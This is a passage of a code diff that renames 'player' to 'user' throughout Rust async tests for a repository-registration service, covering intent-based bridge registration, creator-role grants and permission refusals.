-async fn a_pending_row_tells_a_client_from_a_player_with_its_id() {
+async fn a_pending_row_tells_a_client_from_a_user_with_its_id() {
     let Some((pool, fake, svc)) = registry(None).await else { return };
     let inserted = Inserted::new(&pool);
     fake.holds_globally("client p9", &[CREATE_REPO]);
@@ -2075,7 +2075,7 @@ async fn a_pending_row_tells_a_client_from_a_player_with_its_id() {
 
     let other = svc.register(client("p9"), id.to_vec(), "alpha".into()).await;
     assert_error(other, Status::Unavailable, REGISTRATION_PENDING);
-    assert!(fake.grants().is_empty(), "no grant for the player's pending row");
+    assert!(fake.grants().is_empty(), "no grant for the user's pending row");
     assert_eq!(granted(&pool, &id).await, Some(false));
 
     let id = inserted.fresh().await;
@@ -2089,16 +2089,16 @@ async fn a_pending_row_tells_a_client_from_a_player_with_its_id() {
 
 const BRIDGE: &str = "c_bridge";
 
-/// Writes `player`'s `action` intent for `id`, expiring `minutes` after the database's `now()`
+/// Writes `user`'s `action` intent for `id`, expiring `minutes` after the database's `now()`
 /// (negative: expired already).
-async fn intend(pool: &PgPool, id: &RepositoryId, action: &str, player: &str, name: Option<&str>, minutes: i32) {
+async fn intend(pool: &PgPool, id: &RepositoryId, action: &str, user: &str, name: Option<&str>, minutes: i32) {
     sqlx::query(
-        "INSERT INTO lore.repository_intents (repository_id, action, player_id, name, expires_at) \
+        "INSERT INTO lore.repository_intents (repository_id, action, user_id, name, expires_at) \
          VALUES ($1, $2, $3, $4, now() + make_interval(mins => $5))",
     )
     .bind(&id[..])
     .bind(action)
-    .bind(player)
+    .bind(user)
     .bind(name)
     .bind(minutes)
     .execute(pool)
@@ -2141,16 +2141,16 @@ async fn bridged() -> Option<(PgPool, Arc<FakeAuthz>, Service)> {
 }
 
 #[tokio::test]
-async fn the_bridge_with_a_create_intent_registers_as_the_player() {
+async fn the_bridge_with_a_create_intent_registers_as_the_user() {
     let Some((pool, fake, svc)) = bridged().await else { return };
     let inserted = Inserted::new(&pool);
     let id = inserted.fresh().await;
     intend(&pool, &id, CREATE_INTENT, "p1", Some("alpha"), 10).await;
 
     svc.register(client(BRIDGE), id.to_vec(), "alpha".into()).await.unwrap();
-    assert_eq!(fake.calls()[0], Call::Actions("p1".into(), None), "create-repo is checked on the player");
+    assert_eq!(fake.calls()[0], Call::Actions("p1".into(), None), "create-repo is checked on the user");
     let grants = vec![Call::GrantCreator(to_hex(&id), "p1".into(), true)];
-    assert_eq!(fake.grants(), grants, "the creator role goes to the player");
+    assert_eq!(fake.grants(), grants, "the creator role goes to the user");
     assert_eq!(registered_by(&pool, &id).await.as_deref(), Some("p1"));
     assert_eq!(granted(&pool, &id).await, Some(true));
     assert!(!intent_left(&pool, &id, CREATE_INTENT).await, "the mark deletes the intent");
@@ -2158,7 +2158,7 @@ async fn the_bridge_with_a_create_intent_registers_as_the_player() {
     svc.register(client(BRIDGE), id.to_vec(), "alpha".into()).await.unwrap();
     assert_eq!(fake.grants(), grants, "a repeated callback grants nothing");
     let want = vec![change(loreevents::CHANGE_REGISTERED, "alpha", "p1")];
-    assert_eq!(changes(&pool, &id).await, want, "the player is the actor, once");
+    assert_eq!(changes(&pool, &id).await, want, "the user is the actor, once");
 }
 
 /// The insert copies the create intent's description and default branch; a register with no
@@ -2182,7 +2182,7 @@ async fn register_copies_the_create_intents_description_and_default_branch() {
     let want = Some((Some("the game".to_string()), Some("trunk".to_string())));
     assert_eq!(metadata(&pool, &intended).await, want, "copied from the intent");
     assert!(!intent_left(&pool, &intended, CREATE_INTENT).await);
-    svc.register(player("p1"), cli.to_vec(), "beta".into()).await.unwrap();
+    svc.register(user("p1"), cli.to_vec(), "beta".into()).await.unwrap();
     assert_eq!(metadata(&pool, &cli).await, Some((None, None)), "no intent, no description or default branch");
 }
 
@@ -2243,7 +2243,7 @@ async fn an_intent_grants_nothing_by_itself_and_outlives_a_failed_grant() {
     assert_eq!(stored_name(&pool, &id).await, None, "the undo deletes the row");
     assert!(intent_left(&pool, &id, CREATE_INTENT).await, "but keeps the intent");
 
-    // The repeated callback within the expiry registers as the player, never as the bridge.
+    // The repeated callback within the expiry registers as the user, never as the bridge.
     *fake.grant_fails.lock().unwrap() = None;
     svc.register(client(BRIDGE), id.to_vec(), "alpha".into()).await.unwrap();
     assert_eq!(fake.grants().last(), Some(&Call::GrantCreator(to_hex(&id), "p1".into(), true)));
@@ -2252,10 +2252,10 @@ async fn an_intent_grants_nothing_by_itself_and_outlives_a_failed_grant() {
     assert_eq!(changes(&pool, &id).await, vec![change(loreevents::CHANGE_REGISTERED, "alpha", "p1")]);
 }
 
-/// A register interrupted after its insert leaves the player's row pending; the bridge's repeat
+/// A register interrupted after its insert leaves the user's row pending; the bridge's repeat
 /// honours the intent whatever its age, so the row is never stuck pending for the bridge.
 #[tokio::test]
-async fn an_expired_intent_settles_its_players_pending_row() {
+async fn an_expired_intent_settles_its_users_pending_row() {
     let Some((pool, fake, svc)) = bridged().await else { return };
     let inserted = Inserted::new(&pool);
     let id = inserted.fresh().await;
@@ -2270,7 +2270,7 @@ async fn an_expired_intent_settles_its_players_pending_row() {
 }
 
 #[tokio::test]
-async fn the_bridge_with_a_delete_intent_unregisters_as_the_player() {
+async fn the_bridge_with_a_delete_intent_unregisters_as_the_user() {
     let Some((pool, fake, svc)) = bridged().await else { return };
     let inserted = Inserted::new(&pool);
     let id = inserted.fresh().await;
@@ -2284,11 +2284,11 @@ async fn the_bridge_with_a_delete_intent_unregisters_as_the_player() {
     assert_eq!(changes(&pool, &id).await, vec![change(loreevents::CHANGE_UNREGISTERED, "repo", "p1")]);
 }
 
-/// The bridge's global role holds `owner`: a player whose `owner` was revoked after the op wrote
-/// the intent is refused because the player is checked, not the bridge, and once the intent has
+/// The bridge's global role holds `owner`: a user whose `owner` was revoked after the op wrote
+/// the intent is refused because the user is checked, not the bridge, and once the intent has
 /// expired the bridge is refused as itself.
 #[tokio::test]
-async fn a_delete_intent_of_a_player_without_owner_is_refused() {
+async fn a_delete_intent_of_a_user_without_owner_is_refused() {
     let Some((pool, fake, svc)) = bridged().await else { return };
     let inserted = Inserted::new(&pool);
     let id = inserted.fresh().await;
@@ -2342,11 +2342,11 @@ mod leader;
 mod locks;
 mod lore_client;
 mod members;
-mod player;
 mod prune;
 mod reconcile;
 mod revisions;
 mod streams;
 mod token_cache;
+mod user;
 mod user_grpc;
 mod users;
